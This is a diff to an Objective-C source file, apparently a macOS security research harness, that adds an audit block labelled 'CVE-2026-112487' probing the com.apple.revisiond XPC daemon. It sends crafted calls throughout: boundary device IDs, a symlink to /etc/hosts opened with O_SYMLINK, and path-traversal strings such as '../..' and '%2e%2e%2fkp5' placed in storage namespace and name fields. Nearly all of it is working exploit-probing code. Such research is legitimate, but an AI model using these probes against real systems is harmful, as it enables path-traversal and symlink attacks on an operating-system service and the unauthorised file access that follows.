@@ -2620,6 +2620,148 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     [nxNs invalidate];
                                     [report appendFormat:@"  NSXPC(iso-ns:%@) list: %@ (nx=%@)\n", ns, nsRes, nsSt];
                                 }
+
+                                // CVE-2026-112487 path-handling audit on isolated GSProtocol sessions: namespace traversal, O_SYMLINK fd, stagingPrefix dev/UUID bounds
+                                [KPLog.shared append:@"[xpc.daemons] GS path-handling boundary start"];
+                                {
+                                    SEL stgPfxSel2 = NSSelectorFromString(@"stagingPrefixForDevice:volumeUUID:reply:");
+                                    SEL crAddSel2 = NSSelectorFromString(@"createAdditionInStorage:stagedFileDescriptor:creationInfo:completionHandler:");
+                                    // 1) stagingPrefixForDevice:volumeUUID:reply: with dev=0, dev=-1, and synthetic UUID
+                                    NSMutableArray<NSString *> *spHits = [NSMutableArray array];
+                                    struct { const char *lbl; int32_t dev; NSString *uuidStr; } spCases[] = {
+                                        { "dev0", 0, @"00000000-0000-0000-0000-000000000000" },
+                                        { "devMax", -1, @"00000000-0000-0000-0000-000000000001" }
+                                    };
+                                    for (size_t spi = 0; spi < 2; spi++) {
+                                        id nxSp = [(id)[nxCls alloc] initWithMachServiceName:@"com.apple.revisiond" options:0];
+                                        [nxSp setRemoteObjectInterface:nsIface];
+                                        __block NSString *spRes = @"WAIT";
+                                        dispatch_semaphore_t spSem = dispatch_semaphore_create(0);
+                                        [nxSp setInterruptionHandler:^{ spRes = @"INT"; dispatch_semaphore_signal(spSem); }];
+                                        [nxSp setInvalidationHandler:^{ spRes = @"INV"; dispatch_semaphore_signal(spSem); }];
+                                        [nxSp resume];
+                                        id pSp = [nxSp remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                            spRes = [NSString stringWithFormat:@"XPC(%ld)", (long)err.code];
+                                            dispatch_semaphore_signal(spSem);
+                                        }];
+                                        NSUUID *uObj = [[NSUUID alloc] initWithUUIDString:spCases[spi].uuidStr];
+                                        void (^spBlk)(NSString *, NSData *, NSError *) = ^(NSString *pfx, NSData *ext, NSError *e) {
+                                            spRes = [NSString stringWithFormat:@"pfx=%@(ext=%lu,err=%@)", pfx ?: @"nil", (unsigned long)ext.length, e ? @(e.code) : @"0"];
+                                            dispatch_semaphore_signal(spSem);
+                                        };
+                                        ((void (*)(id, SEL, int32_t, id, void (^)(NSString *, NSData *, NSError *)))objc_msgSend)(
+                                            pSp, stgPfxSel2, spCases[spi].dev, uObj, spBlk);
+                                        dispatch_semaphore_wait(spSem, dispatch_time(DISPATCH_TIME_NOW, 500 * NSEC_PER_MSEC));
+                                        [nxSp invalidate];
+                                        [spHits addObject:[NSString stringWithFormat:@"%s=%@", spCases[spi].lbl, spRes]];
+                                    }
+
+                                    // 2) O_SYMLINK open on permanentStorageOpenForHandle
+                                    NSString *symDocPath = [cacheDir stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_symdoc_%d", getpid()]];
+                                    [[NSFileManager defaultManager] removeItemAtPath:symDocPath error:nil];
+                                    int mkSymRc = symlink("/etc/hosts", symDocPath.fileSystemRepresentation);
+                                    NSString *symOpenRes = @"SKIP";
+                                    if (mkSymRc == 0) {
+                                        int symFd = open(symDocPath.fileSystemRepresentation, O_RDONLY | O_SYMLINK);
+                                        if (symFd >= 0) {
+                                            NSFileHandle *symFh = [[NSFileHandle alloc] initWithFileDescriptor:symFd closeOnDealloc:YES];
+                                            id nxSo = [(id)[nxCls alloc] initWithMachServiceName:@"com.apple.revisiond" options:0];
+                                            [nxSo setRemoteObjectInterface:nsIface];
+                                            __block NSString *soSt = @"LIVE";
+                                            dispatch_semaphore_t soSem = dispatch_semaphore_create(0);
+                                            [nxSo setInterruptionHandler:^{ soSt = @"INT"; dispatch_semaphore_signal(soSem); }];
+                                            [nxSo setInvalidationHandler:^{ soSt = @"INV"; dispatch_semaphore_signal(soSem); }];
+                                            [nxSo resume];
+                                            id pSo = [nxSo remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                                symOpenRes = [NSString stringWithFormat:@"XPC(%ld)", (long)err.code];
+                                                dispatch_semaphore_signal(soSem);
+                                            }];
+                                            void (^soBlk)(NSNumber *, NSData *, NSData *, NSError *) = ^(NSNumber *n, NSData *d1, NSData *d2, NSError *e) {
+                                                (void)d1; (void)d2;
+                                                symOpenRes = [NSString stringWithFormat:@"num=%@(err=%@)", n ?: @"nil", e ? @(e.code) : @"0"];
+                                                dispatch_semaphore_signal(soSem);
+                                            };
+                                            ((void (*)(id, SEL, NSFileHandle *, uint64_t, id, void (^)(NSNumber *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                                pSo, openStorSel2, symFh, 10ULL, docIdObj2 ?: @(xpcDocId), soBlk);
+                                            dispatch_semaphore_wait(soSem, dispatch_time(DISPATCH_TIME_NOW, 500 * NSEC_PER_MSEC));
+                                            [nxSo invalidate];
+                                            [symFh closeFile];
+                                            symOpenRes = [symOpenRes stringByAppendingFormat:@":%@", soSt];
+                                        }
+                                        [[NSFileManager defaultManager] removeItemAtPath:symDocPath error:nil];
+                                    }
+
+                                    // 3) Namespace & Name traversal probes on createAdditionInStorage + listAdditionsOfStorage
+                                    NSMutableArray<NSString *> *travHits = [NSMutableArray array];
+                                    id nxTr = [(id)[nxCls alloc] initWithMachServiceName:@"com.apple.revisiond" options:0];
+                                    [nxTr setRemoteObjectInterface:nsIface];
+                                    __block NSNumber *trSid = nil;
+                                    dispatch_semaphore_t trOpenSem = dispatch_semaphore_create(0);
+                                    [nxTr resume];
+                                    id pTrOpen = [nxTr remoteObjectProxyWithErrorHandler:^(NSError *err) { (void)err; dispatch_semaphore_signal(trOpenSem); }];
+                                    ((void (*)(id, SEL, NSFileHandle *, uint64_t, id, void (^)(NSNumber *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                        pTrOpen, openStorSel2, fh, 11ULL, docIdObj2 ?: @(xpcDocId), ^(NSNumber *n, NSData *d1, NSData *d2, NSError *e) {
+                                            (void)d1; (void)d2; (void)e; trSid = n; dispatch_semaphore_signal(trOpenSem);
+                                        });
+                                    dispatch_semaphore_wait(trOpenSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                    if (trSid && protocol_getMethodDescription(gsProto, listStSel2, YES, YES).name != NULL) {
+                                        for (NSString *badNs in @[@"..", @"../..", @"com.apple.documentversions/../../tmp"]) {
+                                            __block NSString *nsListR = @"WAIT";
+                                            dispatch_semaphore_t nlSem = dispatch_semaphore_create(0);
+                                            id pNl = [nxTr remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                                nsListR = [NSString stringWithFormat:@"XPC(%ld)", (long)err.code];
+                                                dispatch_semaphore_signal(nlSem);
+                                            }];
+                                            ((void (*)(id, SEL, int64_t, NSString *, uint64_t, uint64_t, NSData *, void (^)(NSArray *, NSData *, NSData *, id, NSError *)))objc_msgSend)(
+                                                pNl, listStSel2, 11LL, badNs, 0ULL, 0ULL, nil, ^(NSArray *arr, NSData *d1, NSData *d2, id s, NSError *e) {
+                                                    (void)d1; (void)d2; (void)s;
+                                                    nsListR = [NSString stringWithFormat:@"cnt=%ld(e=%@)", arr ? (long)arr.count : -1L, e ? @(e.code) : @"0"];
+                                                    dispatch_semaphore_signal(nlSem);
+                                                });
+                                            dispatch_semaphore_wait(nlSem, dispatch_time(DISPATCH_TIME_NOW, 500 * NSEC_PER_MSEC));
+                                            [travHits addObject:[NSString stringWithFormat:@"list('%@')=%@", badNs, nsListR]];
+                                        }
+                                        // Staged file inside live stagingPrefix -> test crafted kGSAdditionNameSpace / kGSAdditionName
+                                        SEL stgUrlSel = NSSelectorFromString(@"stagingURLforCreatingAdditionWithError:");
+                                        NSURL *stgItemURL = [xpcStore respondsToSelector:stgUrlSel] ?
+                                            ((NSURL *(*)(id, SEL, NSError **))objc_msgSend)(xpcStore, stgUrlSel, NULL) : nil;
+                                        if (stgItemURL) {
+                                            [@"gs_ns_probe" writeToURL:stgItemURL atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                            NSArray<NSDictionary *> *crCases = @[
+                                                @{ @"lbl": @"nsDotDot", @"ns": @"..", @"nm": @"kp5_dotdot" },
+                                                @{ @"lbl": @"nsSlash", @"ns": @"com.apple.documentversions/sub", @"nm": @"kp5_sub" },
+                                                @{ @"lbl": @"nmDot", @"ns": @"com.apple.documentversions", @"nm": @"." },
+                                                @{ @"lbl": @"nmPct", @"ns": @"com.apple.documentversions", @"nm": @"%2e%2e%2fkp5" }
+                                            ];
+                                            for (NSDictionary *cc in crCases) {
+                                                int sfd = open(stgItemURL.path.fileSystemRepresentation, O_RDONLY);
+                                                if (sfd < 0) continue;
+                                                NSFileHandle *sfh = [[NSFileHandle alloc] initWithFileDescriptor:sfd closeOnDealloc:YES];
+                                                __block NSString *crR = @"WAIT";
+                                                dispatch_semaphore_t crSem = dispatch_semaphore_create(0);
+                                                id pCr2 = [nxTr remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                                    crR = [NSString stringWithFormat:@"XPC(%ld)", (long)err.code];
+                                                    dispatch_semaphore_signal(crSem);
+                                                }];
+                                                NSDictionary *cInfo = @{ @"kGSAdditionName": cc[@"nm"], @"kGSAdditionNameSpace": cc[@"ns"] };
+                                                ((void (*)(id, SEL, int64_t, NSFileHandle *, NSDictionary *, void (^)(NSDictionary *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                                    pCr2, crAddSel2, 11LL, sfh, cInfo, ^(NSDictionary *info, NSData *d1, NSData *d2, NSError *e) {
+                                                        (void)d1; (void)d2;
+                                                        crR = [NSString stringWithFormat:@"u=%@(e=%@)", info[@"u"] ?: info[@"kGSAdditionURL"] ?: @"nil", e ? @(e.code) : @"0"];
+                                                        dispatch_semaphore_signal(crSem);
+                                                    });
+                                                dispatch_semaphore_wait(crSem, dispatch_time(DISPATCH_TIME_NOW, 500 * NSEC_PER_MSEC));
+                                                [sfh closeFile];
+                                                [travHits addObject:[NSString stringWithFormat:@"%@=%@", cc[@"lbl"], crR]];
+                                            }
+                                            [[NSFileManager defaultManager] removeItemAtURL:stgItemURL error:nil];
+                                        }
+                                    }
+                                    [nxTr invalidate];
+                                    [report appendFormat:@"  GS pathProbe: sp=[%@] symOpen=%@ trav=[%@]\n",
+                                     [spHits componentsJoinedByString:@","], symOpenRes,
+                                     travHits.count ? [travHits componentsJoinedByString:@","] : @"none"];
+                                }
                             }
                             // Test replaceDocumentWithContentsOfAddition on staged dir containing symlink, then clean up all additions
                             [KPLog.shared append:@"[xpc.daemons] GS replaceWithStgDirSym start"];
